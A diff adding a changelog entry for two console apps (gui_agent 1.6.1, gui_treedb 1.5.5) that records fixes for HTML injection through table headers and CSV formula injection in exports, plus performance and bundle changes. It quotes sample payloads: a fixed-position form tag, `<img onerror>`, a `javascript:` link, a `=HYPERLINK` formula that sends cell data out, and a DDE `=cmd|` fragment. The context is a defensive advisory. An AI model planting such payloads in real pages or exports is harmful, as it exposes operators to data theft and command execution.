@@ -6,6 +6,125 @@ Extracted from `yunetas/yunos/js` into its own repository and consumed back as a
 git **submodule** at `yunos/js` (the same model as `gobj-js` and `gobj-ui`), so
 the JS yunos — the most active-changing layer — evolve on their own line.
 
+## gui_agent 1.6.1, gui_treedb 1.5.5 (2026-12-05)
+
+From the audit of 7.33.0: what a node answers is text, a CSV export writes no formula, and
+readings, live cards and bundles cost less. One release for what the audit wrote as
+gui_agent 1.6.1/1.6.2 and gui_treedb 1.5.4/1.5.5/1.5.6 (main had its own gui_treedb 1.5.4
+already).
+
+### Security
+
+- gui_agent, security: what a node answers is text wherever the console paints it. Up to
+  gui_agent 1.6.0 the `header` (or the `id`) of each column of the `schema` of a command
+  answer went into the header of the answer's table as HTML: Tabulator writes a string
+  `title` with `innerHTML`, and the console gave it no `titleFormatter`. The cells were
+  escaped; the header was not. A node, or any yuno behind its agent, could answer a listing
+  with `"header": "<form action=https://... style=position:fixed;inset:0>"` and put a form, a
+  link or an image in the page of the operator, in the origin that holds the session with the
+  control center. The Content-Security-Policy of the page (`script-src 'self'`) stops an
+  inline handler (`onerror`) and a `javascript:` link, so it was markup, not script, as long
+  as the browser enforces the policy. Now every column of an answer carries gobj-ui's
+  `text_title_formatter`, which hands the title over as a Text node. The filter box of each
+  column keeps its name (`yui_tabulator_name_filters()` reads the `title`, which stays a
+  string).
+- gui_agent: a text answer (the `<pre>` of a string payload, of the raw view and of a
+  comment-only answer such as `help`), the names and parameters of the commands of the `?`
+  popover and the commands of the history are handed to `createElement2()` as Text nodes
+  (`text_node()`), not as bare strings. They were text already under
+  `set_strings_are_text(true)`, the mode of the app, but an answer that starts with `<`
+  logged the WARNING meant for a markup string not migrated yet.
+- gui_agent: up to gui_agent 1.6.0 a `schema` with an item that is not a column (a `null`, a
+  number, a text) threw in the action of the answer (`Cannot read properties of null`), and
+  the panel showed nothing. Such an item, and a column whose `id` is not a text, is now
+  left out with one WARNING for the answer. A `header` that is not a text or a number is not
+  used: the column is titled by its `id`.
+- gui_treedb, security: the same hole in the cards of a tranger topic. The columns of a card
+  are the keys of its records, and the `uflag` cell prints the name of a snap: up to
+  gui_treedb 1.5.4 a record with a key that holds markup put it in the header of the card
+  (Rows and Live), and a snap named with markup put it in every `uflag` cell. Now
+  `tune_columns()` gives every column `text_title_formatter`, and the `uflag` and `sflag`
+  formatters return Text nodes. Their header filters still match the printed text.
+- Tests: a real Tabulator under jsdom for both (`c_agent_console.answer_is_text.test.js`,
+  `tranger_view_record_is_text.test.js`): an answer and a record with `<img onerror>`,
+  `<form>` and `<a href="javascript:">` in every place they are painted leave no element in
+  the page.
+- gui_treedb, security: the CSV a card of `C_TRANGER_VIEW` exports (**Export**) reaches a
+  spreadsheet as data. Up to gui_treedb 1.5.4 it was written by Tabulator's own `"csv"`
+  downloader, which quotes every cell and writes every value as it is, and a spreadsheet reads
+  a cell that starts with `=`, `+`, `-` or `@` as a formula, also inside the quotes. A record
+  is written by whoever feeds the topic (a device, a peer of a gate), so a field
+  `=HYPERLINK("https://...?"&A2,"open")`, or a DDE `=cmd|...`, ran in the spreadsheet of the
+  operator who opened the export. The KEYS of a record are the titles of the columns, and
+  they went out the same way. Now the card downloads with `yui_csv_downloader`
+  (`src/csv_safe.js`): a text that starts with one of the four, or with a tab, a carriage
+  return or a line feed (behind any blanks), gets a single quote in front, the rule of OWASP
+  ("CSV Injection"), with one exception: a text that is a plain number (`"-5"`, `"+3.2"`,
+  `"-1e3"`) is left as it is, and a value that is a number is never touched, so a negative
+  value is still a number in the spreadsheet. What a user sees: `'-pending` and
+  `'+34 600 123 456`, with the quote, in the spreadsheet and in any program that reads the CSV
+  back; nothing takes the quote off. For data with none of these the file is byte for byte
+  the one of 1.5.4. Tests: `csv_safe.test.js` (a real Tabulator in jsdom).
+- gui_treedb: `csv_safe.js` is the twin of gobj-ui's `src/yui_csv.js`, which arrives with
+  gobj-ui 7.33.2. Until this yuno takes that version, the CSV of the topic tables of a
+  treedb (`C_YUI_TREEDB_TOPIC_WITH_FORM`, the library's view) is still written by Tabulator's
+  own downloader. When the range reaches `^7.33.2`, `c_tranger_view.js` imports the library's
+  module and `csv_safe.js` goes.
+
+### Performance
+
+Performance, measured in Chromium (headless, one core, alternated runs, mean and range).
+No library moves: both yunos stay on gobj-ui `^7.33.0` and gobj-js `^7.32.0`. gui_agent takes
+i18next ^27.2.11 and @rollup/plugin-terser ^1.1.0, as gui_treedb 1.5.4 did. `npm audit` finds
+nothing.
+
+- gui_agent, performance: a reading of a yuno paints what it changes. `C_AGENT_MONITOR`
+  ended each reading (two or three per yuno and period) in `render_status()`, which writes
+  the whole status line and the tools and the switch of EVERY card, and it wrote the table
+  of counters of the yuno's card again with each of them, also in the graph mode, where no
+  card is on screen. Now a reading paints its card, the time of the last reading and, with
+  a cpu reading, the memory of the nodes (`paint_reading_status()`); the table of counters
+  is written in the cards mode, when the counters are other ones or the language is; the
+  formatter of the clock is kept by language and time zone. What a reading does not change
+  is painted where it changes (the session, the scenario, the permissions, a control, the
+  view mode, the language), as before. With 40 yunos, one period of readings (80) went
+  from 41.3 ms (34.9-52.1) to 7.0 ms (5.6-7.9) in the graph mode and from 53.9 ms
+  (45.4-69.4) to 22.8 ms (16.6-31.6) in the cards mode; with 10 yunos, from 7.8 ms to 2.5 ms
+  and from 12.5 ms to 7.7 ms: the cost grew with the square of the yunos and now grows with
+  the yunos. Tests: `c_scenarios.wiring.test.js` ("a reading paints what it changes, and
+  nothing else").
+- gui_treedb, performance: a Live card of `C_TRANGER_VIEW` writes the records of one turn
+  together. Each `EV_TRANGER_RECORD_ADDED` was an `addData()` of its own on the card's
+  Tabulator (a redraw), a `getRows()` and a delete per row over the cap (a redraw each).
+  The record is now kept in the card and the view posts `EV_FLUSH_LIVE {key, mode}` to
+  itself (a new internal event, declared in every state as the event that feeds it): every
+  record that comes before it is delivered goes in one `addData()`, newest on top as
+  before, and the rows over `live_max` are deleted with the redraw blocked. A card paused
+  in the same turn holds the rows instead, in order; a card closed in it takes the flush
+  quietly. 400 records into a card of 200: at 5 a turn, 17.7 s (17.3-18.4) of main thread
+  became 4.2 s (3.9-4.5); at 20 a turn, 16.7 s became 1.4 s; at 100 a turn, 15.9 s became
+  0.56 s. At one record a turn it is what it was (26.3 s (21.1-33.0) and 28.3 s
+  (23.0-34.4), inside the noise): a record alone in its turn is still one redraw, and
+  Tabulator's redraw of a `fitDataFill` table is the cost (some 65 ms a record in headless
+  Chromium). Tests: `tranger_view_live_batch.wiring.test.js` (a real Tabulator in jsdom).
+- gui_agent, gui_treedb, build: the bundle is three chunks by who changes them --
+  `vendor` (the third-party libraries), `yuneta` (gobj-js and gobj-ui) and `index` (the
+  app) -- where it was one file (`chunk_of()` in each `vite.config.js`). The page loads the
+  three before the login, the same bytes as before (gui_agent 1,353 kB of JavaScript on
+  the wire, gzip; gui_treedb 1,178 kB): a first visit gains nothing. A release does: a
+  chunk that did not change keeps its name and the browser its copy, so after a release
+  of the app alone a browser that had the page downloads 131 kB instead of 1,352 kB
+  (gui_agent; `index` is 132 kB gzip, `yuneta` 283 kB, `vendor` 956 kB) and 70 kB instead
+  of 1,177 kB (gui_treedb; 70, 255 and 868 kB), and after a raise of gobj-ui `index` and
+  `yuneta`. The stylesheet is still one file with its rules in the order of before (byte
+  for byte the one of the build before, checked); the colour picker of the json editor is
+  still loaded when one is opened. `index-*.js` is still the first script of `index.html`
+  and its name still changes with any change of the page, so what reads it to tell a
+  deployed build (gobj-ui's `npm run deploy-round`) reads the same thing. What loads
+  before the login is NOT reduced by this: that needs the views to be imported when they
+  are opened (G6 is 404 kB gzip, the json editor 301 kB, xterm 88 kB of gui_agent's
+  1,353 kB), a change of how the gclasses of a route are registered, not made here.
+
 ## gui_treedb 1.5.4: maplibre-gl ^6.21.0 (2026-12-04)
 
 - gui_treedb takes maplibre-gl ^6.21.0, i18next ^27.2.11 and @rollup/plugin-terser ^1.1.0.
